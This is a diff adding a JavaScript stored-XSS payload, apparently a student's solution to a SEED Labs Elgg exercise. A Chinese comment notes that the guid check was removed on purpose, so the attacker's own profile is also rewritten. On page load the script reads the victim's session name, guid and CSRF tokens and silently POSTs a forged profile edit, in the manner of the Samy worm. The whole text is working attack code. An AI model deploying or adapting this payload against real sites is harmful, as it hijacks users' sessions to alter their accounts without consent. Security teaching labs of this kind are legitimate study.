@@ -1,0 +1,25 @@
+<script type="text/javascript">
+window.onload = function () {
+  var userName = "&name=" + elgg.session.user.name;
+  var guid     = "&guid=" + elgg.session.user.guid;
+  var ts       = "&__elgg_ts=" + elgg.security.token.__elgg_ts;
+  var token    = "&__elgg_token=" + elgg.security.token.__elgg_token;
+
+  var content = userName + guid + ts + token
+              + "&description=" + encodeURIComponent("Samy is my hero!");
+
+  var samyGuid = 59;
+  var sendurl = "http://www.seed-server.com/action/profile/edit";
+
+  // Question3 实验：删除了 if(elgg.session.user.guid != samyGuid) 这一行，
+  // samy 自己访问自己的资料页时也会触发改写，观察到"自我感染"现象
+  {
+    var Ajax = null;
+    Ajax = new XMLHttpRequest();
+    Ajax.open("POST", sendurl, true);
+    Ajax.setRequestHeader("Content-Type",
+                          "application/x-www-form-urlencoded");
+    Ajax.send(content);
+  }
+}
+</script>
